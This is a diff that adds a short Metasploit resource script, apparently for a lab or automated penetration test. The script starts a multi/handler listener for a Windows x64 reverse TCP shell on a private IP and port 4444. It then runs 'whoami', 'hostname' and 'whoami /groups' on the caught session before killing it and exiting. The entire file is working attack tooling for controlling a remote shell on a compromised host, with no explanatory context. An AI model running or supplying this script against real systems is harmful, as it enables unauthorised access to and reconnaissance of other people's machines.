@@ -1,0 +1,13 @@
+use exploit/multi/handler
+set payload windows/x64/shell_reverse_tcp
+set LHOST 10.200.154.2
+set LPORT 4444
+set ExitOnSession false
+exploit -j
+sleep 55
+sessions -l
+sessions -i 1 -c "whoami & hostname & whoami /groups"
+sleep 5
+sessions -k 1
+sleep 2
+exit -y
